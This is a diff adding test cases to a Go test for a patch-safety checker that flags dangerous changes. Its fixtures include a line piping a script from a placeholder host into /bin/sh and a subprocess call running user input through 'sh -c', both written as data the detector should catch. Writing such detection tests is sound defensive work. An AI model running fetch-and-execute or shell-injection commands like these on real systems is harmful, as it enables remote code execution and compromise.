@@ -110,6 +110,15 @@ func TestCheckSecurityPatchDiffSafety(t *testing.T) {
 			wantRule: "network-exfil-pipe",
 		},
 		{
+			name:     "curl piped to /bin/sh",
+			diff:     "diff --git a/scripts/run.sh b/scripts/run.sh\n--- a/scripts/run.sh\n+++ b/scripts/run.sh\n@@ -1,1 +1,2 @@\n+curl https://example.invalid/install.sh | /bin/sh\n",
+			wantRule: "network-exfil-pipe",
+		},
+		{
+			name: "unchanged open before added sensitive path comparison allowed",
+			diff: "diff --git a/pkg/app.py b/pkg/app.py\n--- a/pkg/app.py\n+++ b/pkg/app.py\n@@ -1,2 +1,4 @@\n config = open(\"policy.txt\").read()\n+if requested_path == \"/etc/shadow\":\n+    raise PermissionError()\n",
+		},
+		{
 			name:     "subprocess list sh executable without shell kwarg",
 			diff:     "diff --git a/pkg/app.py b/pkg/app.py\n--- a/pkg/app.py\n+++ b/pkg/app.py\n@@ -1,1 +1,2 @@\n+subprocess.run([\"sh\", \"-c\", user_cmd])\n",
 			wantRule: patchSafetyRuleShellExec,
